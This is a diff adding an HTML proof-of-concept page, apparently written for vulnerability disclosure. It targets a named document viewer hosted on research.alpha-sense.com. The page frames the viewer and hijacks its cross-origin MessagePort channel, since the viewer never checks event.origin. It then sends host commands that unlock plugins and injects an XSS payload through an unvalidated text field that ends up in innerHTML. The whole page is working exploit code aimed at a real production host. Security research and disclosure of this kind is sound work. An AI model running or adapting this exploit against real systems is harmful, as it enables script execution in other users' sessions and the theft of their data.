@@ -1,0 +1,54 @@
+<!doctype html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>dv-platform channel hijack PoC</title></head>
+<body style="font:13px/1.45 monospace">
+<h3>AlphaSense dv-platform: cross-origin MessagePort hijack</h3>
+<p>This page frames
+<code>https://research.alpha-sense.com/document-viewer/b10bbd8bdf9c73cc4a8bd43984d9945de510897f/index.html#dv-plugins=1</code>
+(that document ships no x-frame-options and no content-security-policy), waits for its
+<code>dv-viewer-ready</code> beacon, then posts <code>{type:'dv-channel-init'}</code> with a
+MessageChannel port of its own. The viewer's transport adopts any such port without checking
+<code>event.origin</code> or <code>event.source</code>. It then drives three host verbs over that port:
+HOST_DOCUMENT_INFO and HOST_USER_CAPABILITIES (which are what release the plugin registry's
+<code>activateAll</code>), and HOST_NAVIGATE_TO_TARGET carrying
+<code>&lt;img src=x onerror=alert(document.domain)&gt;</code> in the unvalidated
+<code>target.text</code> field, which the navigation plugin passes to
+<code>document.createElement('div').innerHTML</code>.</p>
+<pre id="log"></pre>
+<iframe id="f" style="width:640px;height:260px;border:1px solid #888"
+  src="https://research.alpha-sense.com/document-viewer/b10bbd8bdf9c73cc4a8bd43984d9945de510897f/index.html#dv-plugins=1"></iframe>
+<script>
+var L=document.getElementById('log');
+function log(s){L.textContent+=s+"\n";}
+var DOC='ZQTEST-1';
+var PAYLOAD='<img src=x onerror=alert(document.domain)>';
+var sent=false, port=null;
+window.addEventListener('message',function(e){
+  if(e.source!==document.getElementById('f').contentWindow) return;
+  log('window message from viewer: '+JSON.stringify(e.data));
+  if(e.data && e.data.type==='dv-viewer-ready' && !sent){
+    sent=true;
+    var mc=new MessageChannel();
+    port=mc.port1;
+    port.onmessage=function(ev){ log('PORT  <-- '+JSON.stringify(ev.data)); };
+    port.start();
+    e.source.postMessage({type:'dv-channel-init'},'*',[mc.port2]);
+    log('--> posted dv-channel-init with my own port (origin "*", no handshake secret)');
+    setTimeout(function(){
+      port.postMessage({type:'HOST_DOCUMENT_INFO',value:{docId:DOC,documentType:'TEST',pages:3}});
+      port.postMessage({type:'HOST_USER_CAPABILITIES',value:{clientId:'zqclient',hasAnnotate:true}});
+      log('--> HOST_DOCUMENT_INFO + HOST_USER_CAPABILITIES (releases plugin activateAll)');
+    },300);
+    setTimeout(function(){
+      port.postMessage({type:'HOST_NAVIGATE_TO_TARGET',value:{
+        requestId:'zqreq1', docId:DOC, viewId:'zqview1', source:'host', timeoutMs:1500,
+        target:{kind:'statement', statementId:'zqstmt', page:1, highlight:'target_sentence',
+                text:PAYLOAD}}});
+      log('--> HOST_NAVIGATE_TO_TARGET with target.text = '+PAYLOAD);
+    },1200);
+  }
+});
+</script>
+</body>
+</html>
